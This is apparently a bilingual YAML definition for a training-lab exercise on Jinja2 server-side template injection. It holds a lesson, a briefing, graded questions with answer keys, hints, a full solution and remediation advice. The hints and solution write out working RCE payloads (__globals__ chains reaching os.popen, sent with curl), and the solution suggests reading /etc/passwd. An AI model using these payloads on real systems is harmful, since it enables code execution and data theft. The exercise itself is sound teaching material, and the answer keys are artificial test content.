@@ -1,0 +1,233 @@
+id: w06-ssti
+path: web
+area: web
+level: medio
+score: 6
+order: 6
+tags: [ssti, template-injection, jinja2, rce]
+guides: [web-recon, metodo, report]
+cwes: [1336, 94]
+title: {it: "W06 · SSTI e injection nei template", en: "W06 · SSTI and template injection"}
+summary:
+  it: "Un generatore di saluti personalizzati costruisce il template Jinja2 concatenando il tuo input. Confermalo con {{7*7}} e poi trasforma la SSTI in esecuzione di codice sul server."
+  en: "A personalised-greeting tool builds the Jinja2 template by concatenating your input. Confirm it with {{7*7}} and then turn the SSTI into code execution on the server."
+lesson:
+  it: |
+    ## Che cos'è la SSTI (CWE-1336)
+    *Server-Side Template Injection*: un'applicazione genera una pagina con un **motore di template**
+    (Jinja2, Twig, Freemarker…) e inserisce l'input dell'utente **dentro il sorgente del template** invece
+    di passarlo come **dato**. Il motore allora interpreta quell'input come codice del template e lo
+    **valuta** sul server.
+
+    ## Il bug: template costruito per concatenazione
+    La forma corretta passa i dati come variabili:
+    ```
+    Template("Ciao {{ nome }}!").render(nome=nome)   # sicuro: nome è un dato
+    ```
+    La forma vulnerabile costruisce il template **dalla stringa** dell'utente:
+    ```
+    Template("Ciao " + nome + "!").render()          # nome diventa codice del template
+    ```
+    Nel secondo caso, se l'utente scrive `{{7*7}}`, non vede "Ciao {{7*7}}!" ma **"Ciao 49!"**: il motore ha
+    calcolato l'espressione. Questo è il test diagnostico universale della SSTI.
+
+    ## Da SSTI a RCE (CWE-94)
+    In Jinja2 le espressioni accedono agli oggetti Python. Partendo da un **oggetto globale** predefinito
+    (`cycler`, `lipsum`, `joiner`…) si risale ai `__globals__` del modulo che lo definisce, da lì al modulo
+    `os`, e si eseguono comandi di sistema. Non è un semplice XSS: è **esecuzione di codice** con i privilegi
+    del servizio (*Remote Code Execution*).
+
+    ## Come si riconosce
+    - inserisci `{{7*7}}` in ogni punto in cui l'app riflette il tuo input: se compare `49`, il template
+      **valuta** ciò che scrivi;
+    - prova sintassi diverse per capire il motore: `{{7*7}}` (Jinja2/Twig), `${7*7}`, `#{7*7}`;
+    - anche un **errore di sintassi** del template (traceback del motore) è un segnale.
+  en: |
+    ## What SSTI is (CWE-1336)
+    *Server-Side Template Injection*: an application builds a page with a **template engine** (Jinja2, Twig,
+    Freemarker…) and inserts user input **into the template source** instead of passing it as **data**. The
+    engine then interprets that input as template code and **evaluates** it on the server.
+
+    ## The bug: a template built by concatenation
+    The correct form passes data as variables:
+    ```
+    Template("Hello {{ name }}!").render(name=name)   # safe: name is data
+    ```
+    The vulnerable form builds the template **from the user's string**:
+    ```
+    Template("Hello " + name + "!").render()          # name becomes template code
+    ```
+    In the second case, if the user types `{{7*7}}` they do not see "Hello {{7*7}}!" but **"Hello 49!"**: the
+    engine computed the expression. This is the universal diagnostic test for SSTI.
+
+    ## From SSTI to RCE (CWE-94)
+    In Jinja2 expressions reach Python objects. Starting from a built-in **global object** (`cycler`,
+    `lipsum`, `joiner`…) you climb to the `__globals__` of the module that defines it, from there to the `os`
+    module, and run system commands. This is not mere XSS: it is **code execution** with the service's
+    privileges (*Remote Code Execution*).
+
+    ## How to spot it
+    - put `{{7*7}}` everywhere the app reflects your input: if `49` appears, the template **evaluates** what
+      you write;
+    - try different syntaxes to fingerprint the engine: `{{7*7}}` (Jinja2/Twig), `${7*7}`, `#{7*7}`;
+    - even a template **syntax error** (the engine's traceback) is a signal.
+briefing:
+  it: |
+    Il **Portale Soci** del Circolo Aurora è su **http://10.66.26.10/**. C'è uno strumento che genera un
+    **saluto personalizzato**: scrivi il nome di un socio e il portale ti mostra l'anteprima del messaggio di
+    benvenuto.
+    ```
+    /preview?name=Mario   →   Ciao Mario!
+    ```
+    Non serve alcun account.
+
+    Obiettivi:
+    1. l'anteprima **valuta** ciò che scrivi come template: confermalo e poi ottieni l'**esecuzione di
+       codice** sul server, leggendo il file riservato `/app/data/flag.txt` (flag `rce`);
+    2. indica di quale **classe di vulnerabilità** si tratta (sigla), che cosa stampa `{{7*7}}` e a che cosa
+       porta tipicamente.
+
+    Le flag hanno la forma `ACADEMY{...}`.
+  en: |
+    The Circolo Aurora **Members' Portal** is at **http://10.66.26.10/**. It has a tool that builds a
+    **personalised greeting**: type a member's name and the portal shows a preview of the welcome message.
+    ```
+    /preview?name=Mario   →   Ciao Mario!
+    ```
+    No account is needed.
+
+    Goals:
+    1. the preview **evaluates** what you type as a template: confirm it and then get **code execution** on
+       the server, reading the confidential file `/app/data/flag.txt` (flag `rce`);
+    2. state which **vulnerability class** this is (acronym), what `{{7*7}}` prints and what it typically
+       leads to.
+
+    Flags look like `ACADEMY{...}`.
+networks:
+  - {name: lan, subnet: 10.66.26.0/24, attacker: true}
+hosts:
+  - {name: web, build: app, hostname: soci, ips: {lan: 10.66.26.10}, mem_mb: 96, cpus: 0.5}
+flags:
+  - {id: rce, title: {it: "RCE da SSTI in Jinja2", en: "RCE from Jinja2 SSTI"}, points: 50, host: web, path: /app/data/flag.txt, owner: "web:web", mode: "0640"}
+questions:
+  - {id: sigla, points: 5, prompt: {it: "Come si chiama (sigla) la classe di vulnerabilità in cui l'input dell'utente viene valutato dal motore di template lato server?", en: "What is the vulnerability class where user input is evaluated by the server-side template engine called (acronym)?"}, answers: ["ssti", "re:server.?side template injection"]}
+  - {id: settesette, points: 5, prompt: {it: "Che cosa stampa l'anteprima se invii il payload di test {{7*7}}?", en: "What does the preview print if you send the test payload {{7*7}}?"}, answers: ["49", "ciao 49", "re:\\b49\\b"]}
+  - {id: porta, points: 5, prompt: {it: "A che cosa porta tipicamente una SSTI su un server? (parola chiave)", en: "What does an SSTI typically lead to on a server? (keyword)"}, answers: ["rce", "remote code execution", "esecuzione di codice", "code execution", "re:rce|code|esecuzione"]}
+hints:
+  - {cost: 2, text: {it: "La home genera un saluto: `GET /preview?name=Mario` risponde con 'Ciao Mario!'. Il tuo input viene inserito nel messaggio: prova a mettere un'espressione al posto del nome.", en: "The home page builds a greeting: `GET /preview?name=Mario` replies with 'Ciao Mario!'. Your input ends up inside the message: try putting an expression instead of a name."}}
+  - {cost: 3, text: {it: "Invia il payload diagnostico `{{7*7}}` (le graffe vanno codificate: `%7B%7B7*7%7D%7D`): `curl -s 'http://10.66.26.10/preview?name=%7B%7B7*7%7D%7D'`. Se compare 'Ciao 49!', il server valuta il tuo input come template Jinja2 → SSTI.", en: "Send the diagnostic payload `{{7*7}}` (encode the braces: `%7B%7B7*7%7D%7D`): `curl -s 'http://10.66.26.10/preview?name=%7B%7B7*7%7D%7D'`. If 'Ciao 49!' appears, the server evaluates your input as a Jinja2 template → SSTI."}}
+  - {cost: 5, text: {it: "Da un'espressione Jinja2 raggiungi il modulo `os` passando per un oggetto globale predefinito: `{{ cycler.__init__.__globals__.os.popen('cat /app/data/flag.txt').read() }}`. Invialo URL-encoded, p.es. con `curl -G ... --data-urlencode`.", en: "From a Jinja2 expression reach the `os` module through a built-in global object: `{{ cycler.__init__.__globals__.os.popen('cat /app/data/flag.txt').read() }}`. Send it URL-encoded, e.g. with `curl -G ... --data-urlencode`."}}
+solution:
+  it: |
+    ## 1. Ricognizione
+    La home offre un generatore di saluti: l'endpoint è `GET /preview?name=...` e riflette il nome in
+    "Ciao <nome>!". Il valore che scrivi finisce **dentro** il messaggio prodotto dal server: è il punto da
+    testare per un'injection.
+    ```
+    curl -s 'http://10.66.26.10/preview?name=Mario'
+    ```
+
+    ## 2. Conferma della SSTI ({{7*7}})
+    Al posto di un nome invia l'espressione di template `{{7*7}}` (le graffe vanno URL-encoded come
+    `%7B%7B` e `%7D%7D`):
+    ```
+    curl -s 'http://10.66.26.10/preview?name=%7B%7B7*7%7D%7D'
+    ```
+    La pagina risponde **Ciao 49!**: il server ha **calcolato** `7*7`, quindi interpreta il tuo input come
+    template Jinja2. Questa è la SSTI. Equivalente lasciando l'encoding a curl:
+    ```
+    curl -s -G 'http://10.66.26.10/preview' --data-urlencode 'name={{7*7}}'
+    ```
+
+    ## 3. Da SSTI a RCE (flag `rce`)
+    Da un'espressione Jinja2 si raggiunge il modulo `os` passando per l'oggetto globale predefinito `cycler`
+    e i suoi `__globals__`, poi si lancia un comando. Il servizio gira come utente `web`, proprietario del
+    file della flag:
+    ```
+    curl -s -G 'http://10.66.26.10/preview' \
+      --data-urlencode "name={{ cycler.__init__.__globals__.os.popen('cat /app/data/flag.txt').read() }}"
+    ```
+    Forma con l'URL già codificato a mano (stesso risultato):
+    ```
+    curl -s 'http://10.66.26.10/preview?name=%7B%7B%20cycler.__init__.__globals__.os.popen(%27cat%20/app/data/flag.txt%27).read()%20%7D%7D'
+    ```
+    Nel saluto compare `ACADEMY{...}`: è la flag `rce`. Lo stesso meccanismo esegue qualunque comando con i
+    privilegi di `web` — prova `id`, `cat /etc/passwd`, `ls -la /app` sostituendo il comando dentro
+    `popen('...')`.
+
+    **Payload testato:** con la versione di Jinja2 fornita da Debian bookworm (`python3-jinja2`, **3.1.2**) la
+    catena `cycler.__init__.__globals__.os` funziona. Varianti equivalenti utili se un global è filtrato:
+    ```
+    {{ lipsum.__globals__.os.popen('cat /app/data/flag.txt').read() }}
+    {{ self.__init__.__globals__.__builtins__.__import__('os').popen('cat /app/data/flag.txt').read() }}
+    ```
+    Nota: la catena classica `config.__class__.__init__.__globals__[...]` qui **non** funziona, perché questa
+    non è un'app Flask e l'oggetto `config` non esiste nel contesto del template.
+
+    ## 4. Nel report
+    - **SSTI** (CWE-1336) → **esecuzione di codice** (CWE-94): l'input dell'utente viene concatenato nel
+      **sorgente** del template e renderizzato. Rimedi:
+      - non costruire **mai** il template dall'input: passa i dati come **variabili**
+        (`Template("Ciao {{ nome }}!").render(nome=nome)`);
+      - usa template **statici**, caricati da file fidati; l'input utente solo come **contesto**;
+      - se gli utenti devono poter scrivere template, usa un motore **sandboxed** / senza accesso agli
+        oggetti Python (es. `SandboxedEnvironment` di Jinja2, oppure un motore *logic-less* come Mustache) e
+        valida/limita rigidamente;
+      - **l'autoescape NON basta**: protegge l'output dall'XSS, ma non impedisce che l'espressione del
+        template venga **valutata**.
+  en: |
+    ## 1. Recon
+    The home page offers a greeting generator: the endpoint is `GET /preview?name=...` and reflects the name
+    in "Ciao <name>!". The value you type ends up **inside** the message the server builds: that is the spot
+    to test for injection.
+    ```
+    curl -s 'http://10.66.26.10/preview?name=Mario'
+    ```
+
+    ## 2. Confirming the SSTI ({{7*7}})
+    Instead of a name, send the template expression `{{7*7}}` (the braces must be URL-encoded as `%7B%7B`
+    and `%7D%7D`):
+    ```
+    curl -s 'http://10.66.26.10/preview?name=%7B%7B7*7%7D%7D'
+    ```
+    The page replies **Ciao 49!**: the server **computed** `7*7`, so it interprets your input as a Jinja2
+    template. That is the SSTI. Equivalent, letting curl do the encoding:
+    ```
+    curl -s -G 'http://10.66.26.10/preview' --data-urlencode 'name={{7*7}}'
+    ```
+
+    ## 3. From SSTI to RCE (flag `rce`)
+    From a Jinja2 expression you reach the `os` module through the built-in global object `cycler` and its
+    `__globals__`, then run a command. The service runs as user `web`, the owner of the flag file:
+    ```
+    curl -s -G 'http://10.66.26.10/preview' \
+      --data-urlencode "name={{ cycler.__init__.__globals__.os.popen('cat /app/data/flag.txt').read() }}"
+    ```
+    Form with the URL already hand-encoded (same result):
+    ```
+    curl -s 'http://10.66.26.10/preview?name=%7B%7B%20cycler.__init__.__globals__.os.popen(%27cat%20/app/data/flag.txt%27).read()%20%7D%7D'
+    ```
+    `ACADEMY{...}` shows up in the greeting: that is the `rce` flag. The same mechanism runs any command with
+    `web`'s privileges — try `id`, `cat /etc/passwd`, `ls -la /app` by changing the command inside
+    `popen('...')`.
+
+    **Tested payload:** with the Jinja2 version shipped by Debian bookworm (`python3-jinja2`, **3.1.2**) the
+    chain `cycler.__init__.__globals__.os` works. Equivalent variants, handy if one global is filtered:
+    ```
+    {{ lipsum.__globals__.os.popen('cat /app/data/flag.txt').read() }}
+    {{ self.__init__.__globals__.__builtins__.__import__('os').popen('cat /app/data/flag.txt').read() }}
+    ```
+    Note: the classic `config.__class__.__init__.__globals__[...]` chain does **not** work here, because this
+    is not a Flask app and the `config` object does not exist in the template context.
+
+    ## 4. In the report
+    - **SSTI** (CWE-1336) → **code execution** (CWE-94): user input is concatenated into the template
+      **source** and rendered. Fixes:
+      - **never** build the template from input: pass data as **variables**
+        (`Template("Hello {{ name }}!").render(name=name)`);
+      - use **static** templates loaded from trusted files; user input only as **context**;
+      - if users must be able to write templates, use a **sandboxed** engine with no access to Python
+        objects (e.g. Jinja2's `SandboxedEnvironment`, or a *logic-less* engine like Mustache) and validate
+        / restrict strictly;
+      - **autoescape is NOT enough**: it protects the output from XSS, but it does not stop the template
+        expression from being **evaluated**.
